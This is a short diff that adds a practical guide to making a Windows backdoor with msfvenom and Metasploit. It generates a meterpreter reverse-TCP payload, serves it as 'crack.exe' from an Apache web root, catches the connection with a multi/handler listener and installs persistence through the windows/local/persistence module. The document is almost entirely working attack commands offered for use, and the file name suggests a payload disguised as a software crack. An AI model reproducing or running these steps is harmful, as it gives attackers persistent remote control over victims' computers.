@@ -1,0 +1,37 @@
+Practical :
+Creating exe backdoor with msfvenom and making the backdoor persistant
+
+
+In terminal 1:
+sudo ifconfig eth0 (to check system ip address)
+
+sudo msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=kalilinuxip LPORT=2222 -f exe --platform windows -a x64 -o /var/www/html/crack.exe 
+
+sudo msfconsole
+use exploit/multi/handler
+set payload windows/x64/meterpreter/reverse_tcp
+set LHOST kalilinuxip
+set LPORT 2222
+exploit
+
+In terminal 2:
+sudo service apache2 start
+
+Once we get meterpreter connection from target device, please type
+background 
+use exploit/windows/local/persistence
+set payload windows/meterpreter/reverse_tcp
+show options
+sessions
+set SESSION sessionidnumber
+set DELAY 5
+exploit
+use exploit/multi/handler
+set payload windows/meterpreter/reverse_tcp
+set LHOST kalilinuxip
+set LPORT 4444
+exploit
+
+
+
+
